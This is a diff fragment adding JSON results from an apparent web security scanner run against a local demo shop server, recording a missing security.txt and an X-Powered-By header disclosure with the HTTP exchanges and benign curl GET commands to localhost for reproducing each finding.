+          "status": 404,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 12:00:40 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765/.well-known/security.txt",
+        "curl -i http://127.0.0.1:8765/security.txt"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765/.well-known/security.txt",
+        "curl -i http://127.0.0.1:8765/security.txt"
+      ],
+      "sha256": "3b755b08766a182ba8949f4119d81c43d92c89923c9e35a40766fd5170e76b4b"
+    },
+    {
+      "finding": "info-leak|X-Powered-By header discloses stack|http://127.0.0.1:8765",
+      "check": "info-leak",
+      "title": "X-Powered-By header discloses stack",
+      "severity": "low",
+      "target": "http://127.0.0.1:8765",
+      "evidence": "DemoStack/0.9",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Mon, 07 Dec 2026 12:00:40 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "<h1>Demo Shop</h1><link rel='canonical' href='https://127.0.0.1:8765/'><p>Welcome.</p><script src='/static/app.js'></script>",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765"
+      ],
+      "sha256": "143652c9037a2cbae5a5bb974e52bc3b5210929903b5916e81002342bdf3d73c"
+    }
+  ]
+}
